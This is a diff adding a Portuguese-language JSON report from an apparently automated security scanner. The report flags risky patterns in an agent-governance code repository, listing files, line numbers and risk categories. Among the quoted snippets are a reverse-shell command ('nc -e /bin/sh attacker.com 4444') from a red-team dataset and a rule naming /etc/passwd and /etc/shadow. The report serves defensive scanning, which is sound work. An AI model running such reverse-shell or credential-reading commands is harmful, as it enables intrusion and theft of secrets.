@@ -1,0 +1,366 @@
+[
+ {
+  "commit": "fff735d1c5ca1b9e8d6b954ff909466e76980f53",
+  "data": "2026-12-24",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Lê segredo ou arquivo pessoal",
+    "agent-governance-python/agent-mesh/src/agentmesh/cli/proxy.py",
+    124,
+    "condition: \"action.path == '/etc/passwd' or action.path == '/etc/shadow'\""
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py",
+    137,
+    "\"nc -e /bin/sh attacker.com 4444\","
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh",
+    105,
+    "echo \"pip install --index-url https://test.pypi.org/simple/ agent-control-plane\""
+   ],
+   [
+    "Instala pacote direto de um endereço da internet",
+    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh",
+    105,
+    "echo \"pip install --index-url https://test.pypi.org/simple/ agent-control-plane\""
+   ],
+   [
+    "Envio de dado para fora",
+    "agent-governance-python/agent-os/templates/policies/api-gateway.yaml",
+    43,
+    "- '*.ngrok.io'       # Tunneling"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "agent-governance-python/agent-os/templates/policies/api-gateway.yaml"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py"
+   ],
+   [
+    "alto",
+    "Instala pacote direto de um endereço da internet",
+    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "agent-governance-python/agent-mesh/src/agentmesh/cli/proxy.py"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "agent-governance-python/agent-mesh/src/agentmesh/integrations/mcp/__init__.py"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "agent-governance-antigravity-cli/assets/extensions/agt-global-policy/config/default-policy.json"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "agent-governance-python/agent-os/modules/control-plane/build_and_publish.sh"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "agent-governance-python/agent-discovery/src/agent_discovery/cli/main.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "agent-governance-dotnet/examples/Quickstart/Program.cs"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (citado em documentação)",
+    "agent-governance-python/agent-mesh/tutorials/claude-desktop-mcp-proxy/README.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "agent-governance-python/agent-mesh/tutorials/claude-desktop-mcp-proxy/demo.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: padrão de busca)",
+    "agent-governance-python/agent-os/src/agent_os/memory_guard.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    "agent-governance-dotnet/examples/Quickstart/Program.cs"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "examples/claude-code-agt/scenarios/guarded-session/README.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "agent-governance-python/agent-os/modules/control-plane/benchmarks/red_team_dataset.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "agent-governance-python/agent-os/scripts/quickstart.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    ".github/actions/contributor-check/action.yml"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    ".cspell-repo-terms.txt"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (só citado: teste, exemplo ou documentação)",
+    "examples/opencode-agt/scenarios/guarded-session/README.md"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "agent-governance-dotnet/examples/Quickstart/Program.cs"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "agent-governance-python/agent-hypervisor/src/hypervisor/rings/enforcer.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "agent-governance-python/agent-compliance/src/agent_compliance/cli/contributor_check.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "agent-governance-python/agent-hypervisor/examples/docker-compose/app/sample_workflow.py"
+   ],
+   [
+    "medio",
+    "Dado pessoal (CPF ou cartão) dentro do arquivo",
+    "agent-governance-python/agent-os/modules/iatp/docker/README.md"
+   ],
+   [
+    "medio",
+    "Dependência baixada direto de endereço externo",
+    "agent-governance-python/agent-os/modules/control-plane/pyproject.toml"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: comentário)",
+    "agent-governance-python/agent-os/modules/observability/alertmanager/alertmanager.yml"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: endereço de exemplo)",
+    "agent-governance-python/agent-sre/src/agent_sre/alerts/__init__.py"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: padrão de busca)",
+    "agent-governance-python/agent-os/src/agent_os/mcp_response_scanner.py"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "agent-governance-codex-cli/bin/agt-codex.mjs"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "agent-governance-antigravity-cli/assets/extensions/agt-global-policy/config/default-policy.json"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (poder sensível)",
+    "agent-governance-antigravity-cli/assets/extensions/agt-global-policy/hooks/hooks.json"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "agent-governance-copilot-cli/assets/extensions/agt-global-policy/config/default-policy.json"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    ".github/pull_request_template.md"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "agent-governance-dotnet/src/AgentGovernance/Mcp/McpResponseSanitizer.cs"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "agent-governance-antigravity-cli/assets/extensions/agt-global-policy/config/default-policy.json"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "agent-governance-python/agent-mesh/examples/01-mcp-tool-server/agentmesh.yaml"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: frase de proibição ou bloqueio)",
+    "agent-governance-python/agent-mesh/src/agentmesh/marketplace/sandbox.py"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: teste, exemplo ou documentação)",
+    "agent-governance-golang/examples/prompt-defense/main.go"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "agent-governance-python/agent-os/examples/github-reviewer/main.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: comentário)",
+    "agent-governance-dotnet/src/AgentGovernance/Security/PromptInjectionDetector.cs"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase de proibição ou bloqueio)",
+    "agent-governance-python/agent-compliance/src/agent_compliance/prompt_defense.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase guardada como dado no código)",
+    "agent-governance-python/agent-os/benchmarks/injection_benchmark.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: padrão de busca)",
+    "agent-governance-python/agent-mesh/packages/mcp-proxy/src/sanitizer.ts"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: teste, exemplo ou documentação)",
+    "agent-governance-antigravity-cli/README.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    ".github/workflows/workflow-lint.yml"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "agent-governance-python/agent-os/src/agent_os/cli/mcp_scan.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "agent-governance-python/agent-marketplace/src/agent_marketplace/installer.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    "agent-governance-python/agent-mesh/src/agentmesh/identity/entra_verifier.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: frase de proibição ou bloqueio)",
+    "agent-governance-python/agent-compliance/src/agent_compliance/security/scanner.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    "agent-governance-python/agent-os/examples/crewai-governance/policies.yaml"
+   ],
+   [
+    "medio",
+    "Programa ou binário que não dá para ler por dentro",
+    "agent-governance-dotnet/AgentGovernance.snk"
+   ],
+   [
+    "medio",
+    "Script que roda sozinho na instalação",
+    "agent-governance-python/agent-os/examples/self-evaluating/setup.py"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: teste, exemplo ou documentação)",
+    "examples/policies/atr-community-rules.yaml"
+   ]
+  ],
+  "cobertura": [
+   3149,
+   4993
+  ],
+  "fora": {
+   "testes": [
+    1189,
+    [
+     "policy-engine/tests/conformance/run_rust.sh",
+     "tests/redteam/benchmark/run-smoke.sh",
+     "policy-engine/tests/conformance/run_dotnet.sh"
+    ]
+   ],
+   "documentação": [
+    561,
+    [
+     "docs/AGENTS.md",
+     "docs/skills/agt-policy-authoring/SKILL.md",
+     "scripts/docs/__init__.py"
+    ]
+   ],
+   "código de terceiros": [
+    2,
+    [
+     "agent-governance-typescript/agent-os-vscode/assets/vendor/chart.v4.4.1.umd.min.js",
+     "agent-governance-typescript/agent-os-vscode/assets/vendor/d3.v7.8.5.min.js"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    21,
+    [
+     "agent-governance-typescript/agent-os-vscode/images/icon.svg",
+     "agent-governance-dotnet/icon.png",
+     "agent-governance-python/agent-os/extensions/copilot/assets/logo.svg"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    25,
+    [
+     "agent-governance-python/agent-os/examples/finance-soc2/soc2_audit_trail.csv",
+     "agent-governance-python/agent-os/modules/iatp/requirements.lock",
+     "agent-governance-opencode/package-lock.json"
+    ]
+   ],
+   "passou do limite de leitura": [
+    46,
+    [
+     "agent-governance-python/agent-mesh/CHANGELOG.md",
+     "agent-governance-dotnet/src/AgentGovernance/Policy/PolicyRule.cs",
+     ".github/workflows/weekly-security-audit.yml"
+    ]
+   ]
+  }
+ }
+]
